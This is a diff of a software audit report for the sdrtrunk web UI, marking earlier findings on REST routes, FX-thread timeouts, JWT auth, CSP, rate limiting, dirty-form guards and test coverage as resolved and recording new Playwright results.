 **Security dimension:** No
 
-**Problem:** `diagnosticsApi.downloadProcessingReport()` calls `POST /api/v1/diagnostics/reports/processing`; `diagnosticsApi.downloadThreadDump()` calls `POST /api/v1/diagnostics/reports/thread-dump`. Plan specifies `GET /diagnostics/reports/processing` and `GET /diagnostics/reports/threads`.
+**Status refresh:** Resolved in current codebase.
 
-Using POST for a pure data-retrieval operation violates REST semantics, prevents browser-native file download (via `<a href>` or `window.location`), and bypasses HTTP caching. The current implementation works (the client constructs a `Blob` from the response), but the method deviation creates inconsistency in the API surface.
+**Current state:** `DiagnosticsController` now exposes canonical `GET /api/v1/diagnostics/reports/processing` and `GET /api/v1/diagnostics/reports/thread-dump` routes, preserves the prior POST variants as compatibility aliases, and the frontend/generated client now use the GET form.
+
+**Impact:** Restores REST-consistent download semantics without breaking older POST-based callers. Focused Playwright validation confirmed that the processing-report download returns an attachment response from the GET route.
+
+**Residual risk:** None beyond the normal need to regenerate the checked-in client when diagnostics contract changes.
 
 ---
 
 ### F-14 — `FxThreadHelper` Timeout Surfaces as Untyped 500
-**Severity:** Low  
+**Severity:** Resolved (was Low)  
 **Category:** Reliability / Error contract  
 **Regression risk:** Low  
 **Security dimension:** No
 
-**Problem:** `FxThreadHelper.runOnFxThread()` throws `new RuntimeException("Timed out waiting for FX thread dispatch")` on 5-second FX-thread timeout. `GlobalExceptionHandler` has no `@ExceptionHandler(RuntimeException.class)` mapping for this case. Spring Boot's default error handler will produce an opaque HTTP 500.
+**Status refresh:** Resolved in current codebase.
 
-Plan specifies a `FxThreadTimeoutException → 503 Service Unavailable` mapping. That exception class does not exist. The 503 mapping does not exist in `GlobalExceptionHandler`.
+**Current state:** `FxThreadHelper.runOnFxThread()` now throws `FxThreadTimeoutException` on FX-thread timeout, and `GlobalExceptionHandler` maps that exception to `503 Service Unavailable` with `urn:sdrtrunk:error:fx-timeout`. `GlobalExceptionHandlerTest` covers the new ProblemDetail contract.
 
-**Impact:** Clients cannot distinguish a 503 (retryable, FX thread overloaded) from any other 500. The browser cannot apply backoff or retry-after semantics. In a scenario where F-03 or F-04 rate-limit flooding is occurring, the 503 signal would be operationally valuable.
+**Impact:** Clients can now distinguish retryable FX-thread saturation from a generic internal server error and apply more appropriate retry or backoff behavior.
 
-**Fix:** Create `FxThreadTimeoutException extends RuntimeException`; make `FxThreadHelper` throw it; add `@ExceptionHandler(FxThreadTimeoutException.class) → 503 ProblemDetail` to `GlobalExceptionHandler`.
+**Residual risk:** Interrupted waits still fall through the generic internal-error path, so the dedicated 503 contract only applies to true FX-thread timeout overloads.
 
 ---
 
 ### F-15 — `GET /jmbe/releases/latest` Is Undocumented
-**Severity:** Info  
+**Severity:** Resolved (was Info)  
 **Category:** Documentation gap  
 **Regression risk:** None  
 **Security dimension:** No
 
-**Problem:** `jmbeApi.getLatestRelease()` in `client.ts` calls `GET /api/v1/jmbe/releases/latest`. This endpoint does not appear in the plan's controller table. It is implemented and functional (verified by the JMBE Settings section which uses it), but it is absent from `web/specs/openapi.json`'s operation list (if not auto-generated).
+**Status refresh:** Resolved in current codebase.
 
-**Fix:** Ensure the endpoint has an `@Operation` annotation and appears in the generated OpenAPI spec.
+**Current state:** `JmbeController.getLatestRelease()` carries `@Operation(summary = "Fetch the latest JMBE release metadata from GitHub")` and the endpoint appears in both `web/specs/openapi.json` and the regenerated SDK (`getLatestRelease` in `sdk.gen.ts`). The `jmbeApi.getLatestRelease()` wrapper in `client.ts` now calls the generated operation rather than `apiClient.get` directly, completing the migration of the JMBE domain.
 
 ---
 
 ### F-16 — Plan-Specified Hook Files Not Present
-**Severity:** Info  
+**Severity:** Resolved (was Info)  
 **Category:** Refactor gap  
 **Regression risk:** None  
 **Security dimension:** No
 
-**Problem:** Plan specifies `useLiveEvents.ts`, `useChannelState.ts`, `useSystemStatus.ts`, `useSpectralData.ts` as standalone reusable hooks in `web/src/hooks/`. Their logic is inlined directly in page components (`Dashboard`, `NowPlaying`, `ChannelDetail`, `SpectrumView`).
+**Status refresh:** Resolved in current codebase.
 
-**Impact:** No functional regression. However, inline subscription logic is harder to unit-test and leads to duplication (both `Dashboard` and `NowPlaying` subscribe to `/topic/channels/state` with independent `useStompSubscription` calls).
+**Current state:** All four plan-specified hooks now exist in `web/src/hooks/`:
+
+| Hook | File | Replaces |
+|---|---|---|
+| `useChannelState` | `useChannelState.ts` | Inline `useStompSubscription` + `useState` + seeding `useEffect` in `Dashboard` and `NowPlaying` |
+| `useSystemStatus` | `useSystemStatus.ts` | Inline `useStompSubscription` + `useState` + seed `useEffect` in `Dashboard` |
+| `useLiveEvents` | `useLiveEvents.ts` | Inline `useStompSubscription` + `useState` for `/topic/events` in `Dashboard` and `NowPlaying` |
+| `useSpectralData` | `useSpectrumStream.ts` | Already extracted (pre-existing) |
+
+`Dashboard.tsx` and `NowPlaying.tsx` now import and use the three new hooks. The duplicated STOMP subscription blocks, seeding `useEffect` calls, and related `useState` declarations have been removed. TypeScript compiles cleanly after the refactor.
+
+**Residual:** `ChannelDetail.tsx` inlines its own `/topic/events/{uuid}` subscription (single-event variant with REST-history seeding and deduplication logic) — this is distinct enough from the global-events hook to justify keeping it inlined.
 
 ---
 
-### F-17 — Phase 7 Entirely Unimplemented
+### F-17 — Phase 7 Is Partially Implemented
 **Severity:** Info (Planned future work)  
 **Category:** Planned / Not yet due  
 **Regression risk:** None  
 **Security dimension:** Partial (JWT)
 
 **Items not yet started:**
-- JWT auth (`AuthController`, refresh tokens, token storage)
 - Reverse-proxy base-path support (`server.servlet.context-path` configuration)
 - Browser notifications API integration
 - Keyboard shortcut registry
 - Theme toggle (dark/light)
 - Full responsive design pass (mobile/tablet breakpoints)
-- E2E test suite (Playwright or Cypress)
+- Broader E2E coverage across the remaining P0 flows
 
-None of these are regressions — they are explicitly unchecked Phase 7 checkboxes. However, the absence of JWT auth means the Phase 7 security hardening (F-05 credential storage, F-06 CSP) cannot be fully resolved until Phase 7 is underway.
+**Already implemented from the Phase 7 security scope and readiness baseline:**
+- JWT auth (`AuthController`, access tokens, refresh-cookie flow, in-memory access token storage)
+- CSP via `JwtSecurityConfig`
+- Baseline Playwright coverage for login redirect/resume, dashboard load, diagnostics render, and processing-report download
+
+None of the remaining items are regressions — they are still future work rather than missing foundational security controls.
+
+---
+
+### F-18 — `heapUsedMb` / `heapTotalMb` Always Zero in Headless / Web-Only Mode
+**Severity:** Medium (incorrect UI metrics, no security or data-loss risk)  
+**Category:** Bug (runtime behaviour diverges from spec)  
+**Regression risk:** None (additive fix)  
+**Security dimension:** None
+
+**Problem:** `SystemService.getStatus()` and `SystemService.getResources()` read heap values from `ResourceMonitor.memoryUsedProperty()` and `ResourceMonitor.memoryAllocatedProperty()` — JavaFX `LongProperty` fields whose values are populated only inside a `Platform.runLater()` callback scheduled by a background timer. When the sdrtrunk server is run in headless mode or without an active JavaFX application thread, those callbacks are never processed and both properties remain at their initialised value of `0`. Confirmed against a live server: `GET /api/v1/system/status` and `GET /api/v1/system/resources` returned `{"heapUsedMb": 0, "heapTotalMb": 0}` despite the JVM consuming several hundred MB.
+
+The same indirection applied to `cpuPercent`, which also came from a JavaFX `DoubleProperty` updated only via `Platform.runLater()`.
+
+**Fix:** `SystemService` now reads heap and CPU metrics directly from JVM APIs instead of through the JavaFX property chain:
+- `Runtime.getRuntime().totalMemory()` → heap total
+- `Runtime.getRuntime().totalMemory() - Runtime.getRuntime().freeMemory()` → heap used
+- `ManagementFactory.getOperatingSystemMXBean().getSystemLoadAverage() / Runtime.getRuntime().availableProcessors()` → CPU load (same formula as `ResourceMonitor`, without FX-thread dependency)
+
+The `ResourceMonitor` dependency was removed from `SystemService` entirely since it was no longer needed.
+
+**Evidence:** Source change in `SystemService.java`; `ResourceMonitor` parameter removed from constructor and `WebConfiguration.systemService()` bean factory; `SystemServiceTest.getResources_heapMetricsAreNonZero()` added to assert `heapTotalMb > 0` and `heapUsedMb ∈ [0, heapTotalMb]`; all tests pass (`./gradlew test --tests "io.github.dsheirer.web.service.SystemServiceTest"`).
+
+**Status refresh:** Resolved in current codebase.
+
+---
+
+### F-19 — CSP `media-src` Missing, Blocking Audio Player `blob:` URLs
+**Severity:** Medium (audio playback broken in auth-enabled deployments)  
+**Category:** Bug (CSP misconfiguration)  
+**Regression risk:** None (additive directive)  
+**Security dimension:** None (relaxes only `media-src`, adds no new privilege)
+
+**Problem:** `JwtSecurityConfig.CSP_POLICY` did not include a `media-src` directive. Per the CSP spec, when `media-src` is absent the browser falls back to `default-src`, which was set to `'self'`. The audio player creates `blob:` object URLs from buffered audio chunks and passes them to an `<audio>` element. Because `blob:` was not permitted by `default-src`, the browser blocked the media load and logged:
+
+```
+Loading media from 'blob:http://localhost:18081/…' violates the following
+Content Security Policy directive: "default-src 'self'". Note that
+'media-src' was not explicitly set, so 'default-src' is used as a fallback.
+The action has been blocked.
+```
+
+**Fix:** Added `media-src 'self' blob:` to `CSP_POLICY` in `JwtSecurityConfig`. This is the minimum necessary grant: same-origin audio endpoints (`'self'`) and the `blob:` URLs created client-side when buffering audio. No other fetch or execution surface is widened.
+
+**Evidence:** Source change in `JwtSecurityConfig.java` (single line added to `CSP_POLICY` constant); `JwtSecurityConfigTest.cspPolicy_containsRequiredDirectives()` updated to assert `media-src 'self' blob:`; tests pass (`./gradlew test --tests "io.github.dsheirer.web.security.JwtSecurityConfigTest"`).
+
+**Status refresh:** Resolved in current codebase.
 
 ---
 
@@ -468,22 +529,23 @@ None of these are regressions — they are explicitly unchecked Phase 7 checkbox
 ### 6.1 Authentication and Authorization
 
 **What it does:**  
-HTTP Basic auth enforced by `BasicAuthSecurityConfig`. Credentials stored as a bcrypt hash in `WebServerPreference`. `AuthenticationEntryPoint` returns RFC 9457 `ProblemDetail` on 401 (no `WWW-Authenticate` redirect). All `/ws/**` paths are explicitly unauthenticated — a documented design decision for LAN use.
+JWT auth enforced by `JwtSecurityConfig` for `/api/**` when web auth is enabled, with `/api/v1/auth/**` remaining public for login, refresh, logout, and query-token issuance. `AuthController` issues 15-minute access tokens plus a 7-day `httpOnly; SameSite=Strict` refresh cookie, and those auth issuance paths are now rate-limited via `MutationRateLimiter`. All `/ws/**` paths remain explicitly unauthenticated — a documented design decision for LAN use.
 
 **Correct:**  
 - Bcrypt hashing with `BCryptPasswordEncoder` is properly applied
 - Stateless session policy (`STATELESS`) prevents server-side session fixation
 - CSRF disabled — appropriate for a stateless API
+- Access token is kept in module memory only; no active `web/src` code uses `sessionStorage` or `localStorage` for auth secrets
+- Refresh token is cookie-scoped to `/api/v1/auth/refresh`, rotated on refresh, and cleared on logout
+- Login, refresh, query-token, and logout paths are rate-limited and covered by controller regression tests
+- `JwtSecurityConfig` applies CSP headers on all responses
 - Open-redirect guard in `routing.ts` (`sanitizeRedirectPath`) correctly rejects `//`-prefixed, `\`-containing, and external paths
-- On `401`, authStore clears credentials and redirects to `/login`
+- On `401`, authStore clears the in-memory token and redirects to `/login`
 
 **Incomplete / Incorrect:**
-- Credentials stored in `sessionStorage` (see F-05)
-- No CSP (see F-06)
-- No rate limiting on login endpoint (no `LoginController` limiting basic-auth attempts)
-- `/ws/**` unauthenticated: while documented, a compromised LAN host can directly subscribe to all STOMP topics with no auth challenge at all
+- `/ws/**` remains `permitAll`: while documented, a compromised LAN host can still subscribe to STOMP topics with no auth challenge at all
 
-**Risk:** High before Phase 7 JWT work hardens this surface.
+**Risk:** Low-Medium for LAN deployment; still Medium for broader network exposure because WebSocket transport remains unauthenticated by design.
 
 ---
 
@@ -495,7 +557,7 @@ STOMP subscriptions to `/topic/system/status`, `/topic/events`, `/topic/channels
 **Correct:** Subscription wiring matches plan. REST seed queries prevent empty state on load. Loading and error states rendered.
 
 **Incomplete / Incorrect:**
-- No `ErrorBoundary` (see F-01) — a malformed STOMP frame processed by a reducer will crash the dashboard
+- Global `ErrorBoundary` now contains render failures, but there is still no route-local boundary if finer-grained recovery is desired
 - Inline STOMP subscription logic (see F-16) — duplicated with `NowPlaying`
 
 ---
@@ -508,8 +570,10 @@ Real-time call feed. Subscribes to `/topic/calls`, `/topic/channels/state`, `/to
 **Correct:** Subscription topics match plan. Call card rendering correct.
 
 **Incomplete / Incorrect:**
-- `/monitoring/events` sub-route and `EventTable` absent (see F-08)
 - No dirty-form protection for any filter settings (minor, as these are session state only)
+
+**Current extension:**
+- `/monitoring/events` now provides a dedicated `EventTable` backed by `GET /api/v1/events` plus live `/topic/events` merges.
 
 ---
 
@@ -522,11 +586,11 @@ Real-time call feed. Subscribes to `/topic/calls`, `/topic/channels/state`, `/to
 - Per-channel event history seeded from `GET /api/v1/channels/{id}/events`
 - Signal quality panel subscribes correctly to `/topic/channels/signal`
 - Dual-path routing (`/channels/{id}` for numeric ID, `/channels/uuid/{uuid}` for UUID) works as implemented even though it deviates from the plan table
+- Channel editing now has dirty-form blocking via `useBlocker` + confirmation flow
+- Channel mutations are rate-limited in `ChannelController`
 
 **Incomplete / Incorrect:**
-- No dirty-form protection on channel editing (see F-02)
-- `ChannelController` not rate-limited (see F-03)
-- No ErrorBoundary (see F-01)
+- No material channel-specific blocker remains from F-01/F-02/F-03; the remaining risks are broader platform concerns such as limited E2E breadth and still-static reverse-proxy/STOMP validation.
 
 ---
 
@@ -536,6 +600,8 @@ Real-time call feed. Subscribes to `/topic/calls`, `/topic/channels/state`, `/to
 `TunerList`. Full tuner display, hardware gain/correction controls, enable/disable, frequency override, spectrum launch. Subscribes to `/topic/tuners/state`.
 
 **Correct:** STOMP subscription wiring correct. REST calls match controller. Hardware-specific controls (LNA, IF, mixer, BGT, AGC) rendered conditionally via `hasHardwareControls()`.
+
+- Advanced tuner controls now block navigation when the editor is dirty
 
 **Incomplete / Incorrect:**
 - `tunersApi.setFrequency` uses `PUT /tuners/frequency` (body-based) rather than `PUT /tuners/{id}/frequency` path-based form specified in plan. Both variants exist in `TunerController`, making this a documentation inconsistency rather than a functional bug.
@@ -551,7 +617,6 @@ Real-time call feed. Subscribes to `/topic/calls`, `/topic/channels/state`, `/to
 
 **Incomplete / Incorrect:**
 - No fallback when `BigInt` is unavailable (very old browsers)
-- Spectrum canvas tab will crash the full app if `useSpectrumStream` throws during render (no ErrorBoundary — F-01)
 
 ---
 
@@ -564,7 +629,7 @@ Real-time call feed. Subscribes to `/topic/calls`, `/topic/channels/state`, `/to
 
 **Incomplete / Incorrect:**
 - Phase 4 verification items (mConsumerCount tracking test, virtual cable test) remain unchecked in the plan
-- Audio stream inherits the `sessionStorage` credential risk (F-05): the Basic auth value read from `sessionStorage` is injected as the `Authorization` request header
+- No dedicated regression test was found for the query-token fallback playback path used when browsers cannot send custom headers from media elements
 
 ---
 
@@ -575,9 +640,10 @@ Real-time call feed. Subscribes to `/topic/calls`, `/topic/channels/state`, `/to
 
 **Correct:** Rate-limited mutations. Plan-specified DTO shapes match implementation.
 
+- Alias editor now blocks navigation when dirty
+
 **Incomplete / Incorrect:**
-- No dirty-form protection (see F-02)
-- User-controlled alias name and identifier fields rendered in UI — these are potential XSS injection points if not sanitised. React JSX escapes by default so this is low risk, but the absence of CSP (F-06) removes the safety net.
+- No targeted frontend tests were found for the most complex alias editing flows.
 
 ---
 
@@ -588,9 +654,11 @@ Full CRUD for broadcast channels and their alias-list assignments.
 
 **Correct:** Functional implementation present.
 
+- Broadcast mutations are rate-limited
+- Broadcast editor now blocks navigation when dirty
+
 **Incomplete / Incorrect:**
-- No `MutationRateLimiter` (see F-04)
-- No dirty-form protection (see F-02)
+- No targeted frontend tests were found for alias-list assignment flows.
 
 ---
 
@@ -602,7 +670,7 @@ Leaflet map displaying geo-tagged events. STOMP subscription to `/topic/map/enti
 **Correct:** STOMP wiring correct. Initial REST load correct. View persistence correct.
 
 **Incomplete / Incorrect:**
-- Map tile provider is OpenStreetMap (`tile.openstreetmap.org`) — external network request from a LAN-deployed tool. The CSP (F-06) will need to explicitly allow this origin once added.
+- Map tile provider is OpenStreetMap (`tile.openstreetmap.org`) — external network request from a LAN-deployed tool. The current CSP now explicitly allows this origin, so any future tile-provider change must keep CSP aligned.
 - No offline tile fallback.
 
 ---
@@ -610,14 +678,15 @@ Leaflet map displaying geo-tagged events. STOMP subscription to `/topic/map/enti
 ### 6.11 Diagnostics
 
 **What it does:**  
-Polls `GET /system/status` every 5 seconds. Downloads processing report and thread dump via POST. Log viewer reads `WebLogBuffer` via REST.
+Polls `GET /system/status` and `GET /system/resources` every 5 seconds. Downloads processing report and thread dump via canonical GET endpoints (with POST compatibility aliases preserved server-side). Log viewer reads `WebLogBuffer` via REST.
 
-**Correct:** Log ring buffer in `WebLogBuffer` prevents unbounded memory growth.
+**Correct:**
+- Log ring buffer in `WebLogBuffer` prevents unbounded memory growth.
+- `Diagnostics` now consumes the dedicated `/system/resources` contract for CPU, heap, and thread metrics.
+- Diagnostics report downloads now use canonical GET routes, and the processing-report flow is covered by focused Playwright validation.
 
 **Incomplete / Incorrect:**
 - No live STOMP subscription — all metrics are REST-polled. A 5-second poll interval is acceptable but creates visual lag compared to STOMP push.
-- Diagnostics report download uses `POST` (see F-13)
-- `GET /system/resources` endpoint missing (see F-09) — JVM heap metrics will never be available until this is added
 
 ---
 
@@ -626,11 +695,10 @@ Polls `GET /system/status` every 5 seconds. Downloads processing report and thre
 **What it does:**  
 `RecordingList` polls every 15 seconds. `MessageRecordingViewer` accepts `.bits` file uploads and decodes via `POST /api/v1/recordings/decode`.
 
-**Correct:** `.bits` file type validation in `MessageRecordingViewer` prevents invalid uploads. Stable key generation for decoded messages avoids React reconciliation issues with duplicate rows.
+**Correct:** `.bits` file type validation in `MessageRecordingViewer` prevents invalid uploads. Stable key generation for decoded messages avoids React reconciliation issues with duplicate rows. `RecordingList` now subscribes to `/topic/recordings` and merges newly completed recordings live while keeping its 15-second poll for eventual consistency.
 
 **Incomplete / Incorrect:**
-- No STOMP subscription to `/topic/recordings` (see F-07) — 15-second polling is the only update mechanism
-- Phase 6 verification item (recording/report/JMBE E2E test) remains unchecked
+- Only auth/diagnostics flows have live browser coverage so far; recording/report/JMBE user journeys still lack end-to-end validation.
 
 ---
 
@@ -641,9 +709,11 @@ Polls `GET /system/status` every 5 seconds. Downloads processing report and thre
 
 **Correct:** JMBE install section uses STOMP `/topic/jmbe/status` for live progress. Calibration section uses STOMP subscription for live calibration progress. All 12 sections accounted for.
 
+- Save-capable settings sections now participate in the shared dirty-form guard before route changes or page unload
+- Calibration status now aligns with the canonical `/api/v1/calibration/status` route and the generated client.
+
 **Incomplete / Incorrect:**
-- No dirty-form protection across all 12 sections (see F-02) — especially risky for the `web` section (password changes) and the audio routing section
-- `calibrationApi.getStatus()` path deviation (see F-12)
+- Broader regression coverage across settings save flows remains thin even though the previously documented path drift is resolved.
 
 ---
 
@@ -666,9 +736,10 @@ Polls `GET /system/status` every 5 seconds. Downloads processing report and thre
 
 **Correct:** Implementation is sound. IP extraction correctly prefers the `X-Forwarded-For` header for reverse-proxy deployments.
 
-**Incorrect:**
-- `ChannelController` and `BroadcastController` do not use it (see F-03, F-04)
-- No rate limiting on `POST /recordings/decode` (file upload endpoint) — a large `.bits` file decodes synchronously on the request thread using the JMBE codec. This endpoint is a CPU-exhaustion vector.
+- `ChannelController`, `BroadcastController`, `AuthController`, `DiagnosticsController` report downloads, and `RecordingController` decode paths now use it, with focused regression coverage for the higher-risk routes
+
+**Incomplete / Incorrect:**
+- No live saturation or multi-node verification was performed; the limiter is still an in-process, per-node control rather than a distributed protection layer.
 
 ---
 
@@ -684,17 +755,14 @@ Polls `GET /system/status` every 5 seconds. Downloads processing report and thre
 | `NoResourceFoundException` | 404 |
 | `IllegalArgumentException` | 422 |
 | `InternalServerException` | 500 |
+| `FxThreadTimeoutException` | 503 |
 | `MethodArgumentNotValidException` | 422 |
 | `MethodArgumentTypeMismatchException` | 422 |
 | `AccessDeniedException` | 403 |
 | `AuthenticationException` | 401 |
 | `HttpMessageNotReadableException` | 400 |
 
-**Correct:** RFC 9457 shapes are consistent. `urn:sdrtrunk:error:*` URNs are used for type discrimination. Rejected values are sanitised before logging (credential fields redacted).
-
-**Incorrect:**
-- `FxThreadHelper` timeout throws `RuntimeException`, which has no handler → surfaces as opaque Spring Boot 500 (see F-14)
-- No `@ExceptionHandler(Exception.class)` fallback that logs and returns a safe 500 — unhandled `RuntimeException` subtypes (e.g., `NullPointerException` in a service) go to Spring's default error handling, which may expose stack trace details in some configurations
+**Correct:** RFC 9457 shapes are consistent. `urn:sdrtrunk:error:*` URNs are used for type discrimination. Rejected values are sanitised before logging (credential fields redacted). `FxThreadTimeoutException` now maps to a dedicated 503 response, and the generic `@ExceptionHandler(Exception.class)` fallback logs unexpected failures while returning a safe 500 payload.
 
 ---
 
@@ -714,7 +782,7 @@ Polls `GET /system/status` every 5 seconds. Downloads processing report and thre
 
 **Backend:** `ProblemDetail` shapes are returned consistently. The `getApiErrorMessage()` helper in `client.ts` correctly extracts `detail` from ProblemDetail JSON.
 
-**Frontend:** Individual components use `try/catch` around mutation calls and display inline error banners. However, without an `ErrorBoundary` (F-01), any synchronous state corruption downstream of an error will crash the page.
+**Frontend:** Individual components use `try/catch` around mutation calls and display inline error banners. A global `ErrorBoundary` now catches uncaught render errors, but there is still no structured client-side error telemetry.
 
 **Gap:** STOMP message parse errors (malformed JSON) are not caught in `useStompSubscription`. If a backend publishes a malformed message on a topic, the `JSON.parse` will throw an uncaught exception that React propagates as an unhandled promise rejection (or synchronous render error if the state update triggers an invalid-shape render).
 
@@ -732,7 +800,7 @@ Polls `GET /system/status` every 5 seconds. Downloads processing report and thre
 
 Routing is `createBrowserRouter` (HTML5 history). `sanitizeRedirectPath` guards the `next` query parameter on `/login`. All routes lazy-loaded.
 
-**Gap:** `/monitoring/events` route not registered (F-08). No broad error fallback for unmatched paths (404 page should be verified).
+**Current state:** `/monitoring/events` is now registered and the route tree includes a catch-all `*` → `NotFound` fallback.
 
 ---
 
@@ -748,7 +816,7 @@ Routing is `createBrowserRouter` (HTML5 history). `sanitizeRedirectPath` guards 
 
 ### 7.6 Dirty-Form Handling
 
-**Not implemented.** See F-02. This is the single most dangerous data-loss gap for an SDR operator making configuration changes.
+**Implemented on the audited save-capable surfaces.** Dirty guards now exist in `ChannelDetail`, `AliasList`, `Broadcasts`, `ChannelMaps`, `TunerList` advanced controls, and the save-capable sections of `Settings`. The remaining gap is test coverage rather than a known missing blocker on a major editor surface.
 
 ---
 
@@ -763,12 +831,13 @@ Responsive design: Phase 7 checkboxes indicate this is planned but not yet polis
 ### 7.8 Persistence and Reload
 
 After a hard page reload:
-- Auth credentials re-read from `sessionStorage` (survives reload within same tab)
+- In-memory access token is lost; the UI returns to the login flow
+- Refresh cookie remains available to `/api/v1/auth/refresh`, but no automatic bootstrap refresh was verified in scope of this audit
 - TanStack Query cache is cleared; all data re-fetched from REST
-- STOMP connection re-established by `AppShell`
+- STOMP connection re-established after re-authentication
 - Spectrum binary WS re-established by `SpectrumView`
 
-**Gap:** `sessionStorage` credential persistence enables seamless reload but contradicts the plan's security requirement (F-05). If the user opens a new tab at the same origin, `sessionStorage` is **not** shared between tabs (this is by spec), so the user would need to log in again in the new tab — a usability inconsistency.
+**Gap:** Reload now favors security over seamless persistence: users authenticate again after a full reload even with a valid refresh cookie. This is safer than Web Storage persistence, but it is still a UX trade-off worth documenting.
 
 ---
 
@@ -789,9 +858,9 @@ After a hard page reload:
 | CORS for `/api/**` | ✅ `WebConfiguration.addCorsMappings` with configurable `web.cors.allowed-origins` |
 | CORS for `/ws/spectrum` | ✅ `BinaryWebSocketConfiguration` CORS handler |
 | CORS for `/ws/stomp` (SockJS) | Spring WebSocket CORS handled by `WebMvcConfigurer` registration; same `allowedOrigins` applied |
-| CSP | ❌ Not configured (see F-06) |
+| CSP | ✅ Configured in `JwtSecurityConfig` |
 | CSRF | Disabled (correct for stateless API) |
-| Clickjacking (`X-Frame-Options`) | Not verified — not set by `BasicAuthSecurityConfig`; Spring Security default may add it |
+| Clickjacking (`X-Frame-Options`) | ✅ Covered functionally by CSP `frame-ancestors 'none'`; `X-Frame-Options` not separately verified |
 | `X-Content-Type-Options` | Not verified |
 | HSTS | Not applicable (HTTP-only LAN deployment) |
 
@@ -803,7 +872,7 @@ After a hard page reload:
 
 **Backend:** `WebLogBuffer` ring buffer feeds `DiagnosticsController`. Spring's default `/actuator` endpoints are not enabled for external access (not observed in security config).
 
-**Frontend:** No Sentry, no `window.onerror` global handler, no structured error reporting. Without an ErrorBoundary (F-01), uncaught render errors produce no log output visible to the operator.
+**Frontend:** No Sentry, no `window.onerror` global handler, and no structured error reporting. `ErrorBoundary` now provides operator-visible recovery UI, but there is still no central client-side telemetry.
 
 ---
 
@@ -813,7 +882,7 @@ After a hard page reload:
 - Connect → subscribe in `AppShell` on mount
 - Disconnect on `AppShell` unmount
 - 5-second reconnect delay
-- No heartbeat (see F-10)
+- 10-second incoming/outgoing heartbeat negotiated on both client and server
 - Topics remain subscribed for the lifetime of the page, correctly cleaned up in `useStompSubscription` return function
 
 **Binary WS (Spectrum):**
@@ -823,7 +892,7 @@ After a hard page reload:
 
 **Chunked audio:**
 - `MediaSource` + `SourceBuffer` approach; buffer trim prevents unbounded growth
-- Auth header injected via `fetch` (not native browser download) — correct for Basic auth
+- Auth header injected via `fetch` using the Bearer access token; short-lived query-token fallback exists for environments where native media playback cannot send headers
 - Connection refresh on 401 triggers re-login
 
 ---
@@ -850,75 +919,82 @@ No load testing was possible with source-only review. Observations:
 | `MapController` | `MapControllerTest` | ✅ |
 | `PlaylistController` | `PlaylistControllerTest` | ✅ |
 | `MutationRateLimiter` | `MutationRateLimitedControllerTest` | ✅ |
-| `ChannelController` | None | ❌ No test for start/stop/CRUD |
-| `BroadcastController` | None | ❌ |
+| `WebEventBridgeService` | `WebEventBridgeServiceTest` | ✅ Decode latency + recording publish coverage |
+| `JwtSecurityConfig` | `JwtSecurityConfigTest` | ✅ Auth + CSP behavior |
+| `ChannelController` | `ChannelControllerTest` | ✅ Rate-limit regression coverage |
+| `BroadcastController` | `BroadcastControllerTest` | ✅ Rate-limit regression coverage |
 | `AudioController` | None | ❌ |
-| `DiagnosticsController` | None | ❌ |
-| `RecordingController` | None | ❌ |
+| `DiagnosticsController` | `DiagnosticsControllerTest` | ✅ GET/POST report-download contract coverage |
+| `RecordingController` | `MutationRateLimitedControllerTest` | ⚠ Decode rate-limit slice only |
 | `TunerController` | None | ❌ |
-| `SystemController` | None | ❌ |
+| `SystemController` | `WebControllerTest` | ✅ System status/info/resources coverage |
 | `IconController` | None | ❌ |
 | `JmbeController` | None | ❌ |
 | `PreferenceController` | None | ❌ |
 | `SpectrumController` | None | ❌ |
-| Frontend unit tests | None | ❌ No Vitest/Jest tests in `web/` |
-| E2E tests | None | ❌ Phase 7 unchecked |
+| Frontend unit tests | `useChannelTypeOptions.test.ts`, `stableEvents.test.ts`, `ChannelDetail.test.ts`, `settingsDirty.test.ts`, `recordings.test.ts`, `stompStore.test.ts`, `authRouting.test.ts`, `ErrorBoundary.test.ts` | ⚠ Utility/store/class-state coverage present; component coverage still thin |
+| E2E tests | `auth-and-diagnostics.spec.ts` | ✅ Baseline auth/diagnostics browser coverage |
 
-The `MutationRateLimitedControllerTest` and Phase2/3 tests provide meaningful coverage for the tested areas. However, the two highest-risk controllers (`ChannelController`, `BroadcastController`) have zero test coverage.
+The `MutationRateLimitedControllerTest`, `JwtSecurityConfigTest`, auth/diagnostics/channel/broadcast controller tests, and the current frontend utility/store tests provide meaningful coverage for several higher-risk paths. Frontend regression coverage now also exercises auth redirect sanitization/bootstrap helpers and `ErrorBoundary` reset behavior, while Playwright covers the first live auth/diagnostics browser flows. Coverage is still thin for Audio, full Recording workflows, Tuner, Icon, Jmbe, Preference, Spectrum, and broader end-to-end user journeys.
 
 ---
 
 ## 8. End-to-End Results
 
-No live server was available during this audit. All E2E flows listed below were assessed by static analysis only.
+Focused live validation was performed against the embedded app at `http://127.0.0.1:18080` with web auth enabled. The table below distinguishes flows verified in Playwright from those still assessed by static analysis only.
 
 | Flow | Method | Result | Notes |
 |---|---|---|---|
-| Login → Dashboard → live STOMP status updates | Static analysis | ✅ Wiring correct | Cannot confirm STOMP reconnect behavior |
+| Login redirect → requested route resume | Playwright + live server | ✅ Verified | Visiting `/diagnostics` while logged out redirected to `/login`, then resumed `/diagnostics` after successful auth |
+| Login → Dashboard → live STOMP status updates | Playwright + live server | ✅ Baseline verified | Dashboard loaded after auth and rendered a live-updates connection state; reconnect behavior under real proxy interruption is still untested |
+| Diagnostics report download | Playwright + live server | ✅ Verified | `Download Processing Report` triggered `GET /api/v1/diagnostics/reports/processing` and returned an attachment response |
 | Tune SDR → open Spectrum view → binary WS frames | Static analysis | ✅ Frame decode correct | Cannot confirm frame timing |
-| Start a channel → observe `/topic/channels/state` update | Static analysis | ✅ Bridge wiring present | Rate limiter gap (F-03) means no protection against floods |
-| Create alias → assign identifier → save | Static analysis | ⚠ Partial | No dirty-form protection (F-02) |
-| Complete recording → RecordingList updates | Static analysis | ❌ Gap | Only via 15s poll; no STOMP push (F-07) |
-| Navigate away from unsaved channel edit | Static analysis | ❌ Data loss | No useBlocker (F-02) |
-| Page crash (component throw) → recovery | Static analysis | ❌ No recovery | No ErrorBoundary (F-01) |
-| STOMP heartbeat idle → proxy timeout → reconnect | Static analysis | ❌ Silent loss | No heartbeat config (F-10) |
-| Auth credential XSS read from sessionStorage | Static analysis | ⚠ Theoretical risk | Depends on XSS vector; no CSP (F-06) |
+| Start a channel → observe `/topic/channels/state` update | Static analysis | ✅ Bridge wiring present | Controller rate limiter now protects the mutation path |
+| Create alias → assign identifier → save | Static analysis | ✅ Guarded | Alias editor is dirty-guarded; no live browser verification was performed |
